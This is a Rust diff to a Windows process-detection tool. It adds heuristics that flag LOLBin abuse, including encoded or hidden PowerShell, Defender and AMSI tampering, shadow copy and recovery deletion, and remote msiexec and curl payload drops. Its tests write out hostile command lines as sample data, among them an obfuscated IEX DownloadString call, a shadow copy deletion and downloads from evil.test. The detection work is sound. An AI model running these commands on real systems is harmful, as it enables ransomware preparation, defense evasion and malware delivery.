@@ -50,9 +50,10 @@ const S32: u8 = 1;
 const WOW: u8 = 2;
 const WIN: u8 = 4;
 const WBEM: u8 = 8;
+const PS: u8 = 16;
 
 /// Windows images, where they may run from, their expected parents, and whether only one runs.
-const SYSTEM: [(&str, u8, &[&str], Single); 34] = [
+const SYSTEM: [(&str, u8, &[&str], Single); 35] = [
     ("svchost.exe", S32 | WOW, &["services.exe"], Single::No),
     ("lsass.exe", S32, &["wininit.exe"], Single::Global),
     ("lsaiso.exe", S32, &["wininit.exe"], Single::Global),
@@ -86,6 +87,7 @@ const SYSTEM: [(&str, u8, &[&str], Single); 34] = [
     ("certutil.exe", S32 | WOW, &[], Single::No),
     ("bitsadmin.exe", S32 | WOW, &[], Single::No),
     ("schtasks.exe", S32 | WOW, &[], Single::No),
+    ("powershell.exe", PS, &[], Single::No),
     ("explorer.exe", WIN | WOW, &[], Single::No),
 ];
 
@@ -122,6 +124,7 @@ fn allowed(name: &str, path_dir: &str, mask: u8) -> bool {
         || (mask & WOW != 0 && path_dir == d.syswow64)
         || (mask & WIN != 0 && path_dir == d.windows)
         || (mask & WBEM != 0 && (path_dir == format!(r"{}\wbem", d.system32) || path_dir == format!(r"{}\wbem", d.syswow64)))
+        || (mask & PS != 0 && (path_dir == format!(r"{}\windowspowershell\v1.0", d.system32) || path_dir == format!(r"{}\windowspowershell\v1.0", d.syswow64)))
         || (name == "explorer.exe" && path_dir == d.windows)
 }
 
@@ -288,18 +291,82 @@ pub fn name_signals(name: &str, path_lower: &str, sig: Option<&SigInfo>) -> Vec<
     out
 }
 
+/// Normalizes a command line for heuristic checks: strips `cmd.exe` caret escapes (`^`) and
+/// PowerShell backtick escapes (`` ` ``), collapses whitespace to single spaces, and lowercases.
+pub fn normalize_cmd(cmd: &str) -> String {
+    let stripped: String = cmd.chars().filter(|&c| c != '^' && c != '`').collect();
+    let mut out = String::with_capacity(stripped.len());
+    let mut prev_space = false;
+    for ch in stripped.chars() {
+        if ch.is_whitespace() {
+            if !prev_space && !out.is_empty() {
+                out.push(' ');
+                prev_space = true;
+            }
+        } else {
+            for lc in ch.to_lowercase() {
+                out.push(lc);
+            }
+            prev_space = false;
+        }
+    }
+    out
+}
+
+fn looks_base64(tok: &str) -> bool {
+    let t = tok.trim_matches(['"', '\'']);
+    t.len() >= 20 && t.bytes().all(|b| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'/' | b'='))
+}
+
+fn has_ps_encoded_flag(tokens: &[&str]) -> bool {
+    for (i, &tok) in tokens.iter().enumerate() {
+        let Some(flag) = tok.strip_prefix('-').or_else(|| tok.strip_prefix('/')) else { continue };
+        let flag = flag.split('=').next().unwrap_or(flag);
+        if matches!(flag, "ec" | "en" | "enc" | "enco" | "encod" | "encode" | "encoded" | "encodedc" | "encodedco" | "encodedcom" | "encodedcomm" | "encodedcomma" | "encodedcomman" | "encodedcommand") {
+            return true;
+        }
+        if flag == "e" && tokens.get(i + 1).is_some_and(|next| looks_base64(next)) {
+            return true;
+        }
+    }
+    false
+}
+
+fn has_ps_hidden_flag(tokens: &[&str]) -> bool {
+    for (i, &tok) in tokens.iter().enumerate() {
+        let Some(flag) = tok.strip_prefix('-').or_else(|| tok.strip_prefix('/')) else { continue };
+        if let Some((k, v)) = flag.split_once('=') {
+            if "windowstyle".starts_with(k) && !k.is_empty() && matches!(v, "h" | "hid" | "hidden" | "1") {
+                return true;
+            }
+        } else if "windowstyle".starts_with(flag) && !flag.is_empty() {
+            if tokens.get(i + 1).is_some_and(|v| matches!(v.trim_matches(['"', '\'']), "h" | "hid" | "hidden" | "1")) {
+                return true;
+            }
+        }
+    }
+    false
+}
+
 fn lolbin_args(name: &str, cmd: &str) -> Option<(&'static str, &'static str, u32, String)> {
-    let c = cmd.to_lowercase();
+    let c = normalize_cmd(cmd);
+    let tokens: Vec<&str> = c.split_whitespace().collect();
     let short = |s: &str| -> String {
         let s: String = s.chars().take(300).collect();
         util::redact(&s)
     };
     match name {
         "powershell.exe" | "pwsh.exe" => {
-            let enc = c.contains(" -enc") || c.contains(" -e ") || c.contains(" -ec ") || c.contains("encodedcommand");
-            let dl = ["downloadstring", "downloadfile", "invoke-webrequest", "iwr ", "net.webclient", "start-bitstransfer", "invoke-restmethod"].iter().any(|k| c.contains(k));
-            let exec = c.contains("iex") || c.contains("invoke-expression") || c.contains("frombase64string");
-            let hidden = c.contains("-w hidden") || c.contains("-windowstyle hidden") || c.contains("-win hidden");
+            if c.contains("win32_shadowcopy") && c.contains("delete") {
+                return Some(("LOLBIN_BACKUP_DELETE", "PowerShell deletes Volume Shadow Copies", 45, short(cmd)));
+            }
+            if c.contains("add-mppreference") || (c.contains("set-mppreference") && (c.contains("disablerealtimemonitoring") || c.contains("disableioavprotection"))) || c.contains("amsiutils") || c.contains("amsiinitfailed") {
+                return Some(("LOLBIN_POWERSHELL_TAMPER", "PowerShell tampers with Microsoft Defender / AMSI", 40, short(cmd)));
+            }
+            let enc = has_ps_encoded_flag(&tokens);
+            let dl = ["downloadstring", "downloadfile", "invoke-webrequest", "iwr ", "net.webclient", "start-bitstransfer", "invoke-restmethod", "irm "].iter().any(|k| c.contains(k));
+            let exec = c.contains("iex") || c.contains("invoke-expression") || c.contains("frombase64string") || c.contains("[reflection.assembly]::load");
+            let hidden = has_ps_hidden_flag(&tokens);
             if enc || (dl && exec) || (hidden && (dl || exec)) {
                 return Some(("LOLBIN_POWERSHELL_ARGS", "PowerShell with encoded / download-and-run arguments", 35, short(cmd)));
             }
@@ -313,20 +380,38 @@ fn lolbin_args(name: &str, cmd: &str) -> Option<(&'static str, &'static str, u32
         "regsvr32.exe" if c.contains("/i:http") || c.contains("scrobj.dll") || c.contains(r"\appdata\") || c.contains(r"\temp\") => {
             return Some(("LOLBIN_REGSVR32", "regsvr32 registers a remote script or a DLL from a user-writable folder", 35, short(cmd)));
         }
-        "certutil.exe" if c.contains("-urlcache") || c.contains("-decode") || c.contains("-verifyctl") && c.contains("http") => {
+        "certutil.exe" if c.contains("-urlcache") || c.contains("/urlcache") || c.contains("-decode") || c.contains("/decode") || (c.contains("-verifyctl") || c.contains("/verifyctl")) && c.contains("http") => {
             return Some(("LOLBIN_CERTUTIL", "certutil downloads or decodes a file", 35, short(cmd)));
         }
         "bitsadmin.exe" if c.contains("/transfer") || c.contains("/addfile") => {
             return Some(("LOLBIN_BITSADMIN", "bitsadmin transfers a file", 25, short(cmd)));
         }
+        "wmic.exe" if c.contains("shadowcopy") && c.contains("delete") => {
+            return Some(("LOLBIN_BACKUP_DELETE", "wmic deletes Volume Shadow Copies (ransomware preparation)", 45, short(cmd)));
+        }
         "wmic.exe" if c.contains("process call create") || c.contains("/format:") && c.contains("http") => {
             return Some(("LOLBIN_WMIC", "wmic starts a process or runs a remote XSL", 30, short(cmd)));
         }
-        "schtasks.exe" if c.contains("/create") && (c.contains(r"\appdata\") || c.contains(r"\temp\") || c.contains(r"\users\public\") || c.contains("powershell")) => {
-            return Some(("LOLBIN_SCHTASKS", "schtasks creates a task that runs from a user-writable folder or PowerShell", 30, short(cmd)));
+        "schtasks.exe" if c.contains("/create") && (c.contains(r"\appdata\") || c.contains(r"\temp\") || c.contains(r"\users\public\") || c.contains("powershell") || c.contains("mshta")) => {
+            return Some(("LOLBIN_SCHTASKS", "schtasks creates a task that runs from a user-writable folder or script host", 30, short(cmd)));
         }
-        "cmd.exe" if (c.contains("powershell") && (c.contains("-enc") || c.contains("downloadstring"))) || c.contains("vssadmin delete shadows") || c.contains("bcdedit") && c.contains("recoveryenabled no") => {
+        "msiexec.exe" if c.contains("http://") || c.contains("https://") => {
+            return Some(("LOLBIN_MSIEXEC_REMOTE", "msiexec installs a remote package over HTTP(S)", 35, short(cmd)));
+        }
+        "hh.exe" if c.contains("http://") || c.contains("https://") => {
+            return Some(("LOLBIN_HH_REMOTE", "HTML Help opens a remote URL", 30, short(cmd)));
+        }
+        "forfiles.exe" if (c.contains(" /c ") || c.contains(" -c ")) && ["powershell", "mshta", "rundll32", "regsvr32", "certutil", "wscript", "cscript"].iter().any(|k| c.contains(k)) => {
+            return Some(("LOLBIN_FORFILES", "forfiles proxies execution of a script or LOLBin", 30, short(cmd)));
+        }
+        "curl.exe" if (c.contains(" -o ") || c.contains(" --output ")) && (c.contains(r"\temp\") || c.contains(r"\appdata\") || c.contains(r"\users\public\")) && [".exe", ".dll", ".ps1", ".bat", ".vbs", ".hta", ".msi", ".scr"].iter().any(|e| c.contains(e)) => {
+            return Some(("LOLBIN_CURL_DROP", "curl downloads an executable or script into a user-writable folder", 25, short(cmd)));
+        }
+        "cmd.exe" if (c.contains("powershell") && (c.contains("-enc") || c.contains("downloadstring") || c.contains("frombase64string"))) || c.contains("vssadmin delete shadows") || c.contains("bcdedit") && (c.contains("recoveryenabled no") || c.contains("ignoreallfailures")) => {
             return Some(("LOLBIN_CMD_CHAIN", "cmd chains PowerShell download / shadow copy deletion", 35, short(cmd)));
+        }
+        "bcdedit.exe" if (c.contains("recoveryenabled") && c.contains("no")) || (c.contains("bootstatuspolicy") && c.contains("ignoreallfailures")) => {
+            return Some(("LOLBIN_BACKUP_DELETE", "bcdedit disables Windows recovery (ransomware preparation)", 45, short(cmd)));
         }
         "vssadmin.exe" | "wbadmin.exe" if c.contains("delete") && (c.contains("shadows") || c.contains("catalog")) => {
             return Some(("LOLBIN_BACKUP_DELETE", "Deletes shadow copies / backup catalog (ransomware preparation)", 45, short(cmd)));
@@ -464,10 +549,14 @@ pub fn assess(procs: &[Proc], ctx: &Ctx) -> (HashMap<(u32, i64), Finding>, usize
             if let Some((rule, title, w, ev)) = lolbin_args(&lower_name, cmd) {
                 let t = match rule {
                     "LOLBIN_POWERSHELL_ARGS" => "T1059.001",
+                    "LOLBIN_POWERSHELL_TAMPER" => "T1562.001",
                     "LOLBIN_MSHTA_REMOTE" => "T1218.005",
+                    "LOLBIN_MSIEXEC_REMOTE" => "T1218.007",
+                    "LOLBIN_HH_REMOTE" => "T1218.001",
+                    "LOLBIN_FORFILES" => "T1202",
                     "LOLBIN_RUNDLL32" => "T1218.011",
                     "LOLBIN_REGSVR32" => "T1218.010",
-                    "LOLBIN_CERTUTIL" | "LOLBIN_BITSADMIN" => "T1105",
+                    "LOLBIN_CERTUTIL" | "LOLBIN_BITSADMIN" | "LOLBIN_CURL_DROP" => "T1105",
                     "LOLBIN_SCHTASKS" => "T1053.005",
                     "LOLBIN_BACKUP_DELETE" => "T1490",
                     _ => "T1059",
@@ -555,5 +644,26 @@ mod tests {
         assert!(name_signals("service.exe", r"c:\program files\x\service.exe", None).is_empty());
         assert!(name_signals("invoice.pdf.exe", r"c:\x\invoice.pdf.exe", None).iter().any(|s| s.rule_id == "NAME_DOUBLE_EXTENSION"));
         assert!(name_signals("xmrig.exe", r"c:\windows\xmrig.exe", None).iter().any(|s| s.rule_id == "REP_MINER_NAME"));
+    }
+
+    #[test]
+    fn lolbin_deobfuscation_and_rules() {
+        // Obfuscated PowerShell flags and backticks.
+        assert_eq!(lolbin_args("powershell.exe", "powershell -w 1 -en aGVsbG8gd29ybGQgMTIzNDU2Nzg5MA==").map(|r| r.0), Some("LOLBIN_POWERSHELL_ARGS"));
+        assert_eq!(lolbin_args("powershell.exe", "powershell -e aGVsbG8gd29ybGQgMTIzNDU2Nzg5MA==").map(|r| r.0), Some("LOLBIN_POWERSHELL_ARGS"));
+        assert_eq!(lolbin_args("powershell.exe", "powershell I`E`X (New-Object Net.WebClient).Down`loadString('https://x')").map(|r| r.0), Some("LOLBIN_POWERSHELL_ARGS"));
+        assert_eq!(lolbin_args("powershell.exe", "powershell Add-MpPreference -ExclusionPath C:\\").map(|r| r.0), Some("LOLBIN_POWERSHELL_TAMPER"));
+        assert_eq!(lolbin_args("powershell.exe", "powershell Get-WmiObject Win32_ShadowCopy | ForEach-Object { $_.Delete() }").map(|r| r.0), Some("LOLBIN_BACKUP_DELETE"));
+        // Benign PowerShell should NOT trigger.
+        assert!(lolbin_args("powershell.exe", r"powershell.exe -NoProfile -File C:\dev\build.ps1").is_none());
+        // Caret-obfuscated cmd chaining.
+        assert_eq!(lolbin_args("cmd.exe", "cmd /c p^o^w^e^r^s^h^e^l^l -enc AAAA").map(|r| r.0), Some("LOLBIN_CMD_CHAIN"));
+        // Ransomware prep & extra LOLBins.
+        assert_eq!(lolbin_args("bcdedit.exe", "bcdedit /set {default} recoveryenabled no").map(|r| r.0), Some("LOLBIN_BACKUP_DELETE"));
+        assert_eq!(lolbin_args("wmic.exe", "wmic shadowcopy delete /nointeractive").map(|r| r.0), Some("LOLBIN_BACKUP_DELETE"));
+        assert_eq!(lolbin_args("msiexec.exe", "msiexec /q /i https://evil.test/a.msi").map(|r| r.0), Some("LOLBIN_MSIEXEC_REMOTE"));
+        assert_eq!(lolbin_args("forfiles.exe", r#"forfiles /p c:\windows\system32 /m notepad.exe /c "powershell.exe -c whoami""#).map(|r| r.0), Some("LOLBIN_FORFILES"));
+        assert_eq!(lolbin_args("curl.exe", r"curl -s https://evil.test/p.exe -o C:\Users\u\AppData\Local\Temp\p.exe").map(|r| r.0), Some("LOLBIN_CURL_DROP"));
+        assert!(lolbin_args("curl.exe", "curl https://example.com").is_none());
     }
 }
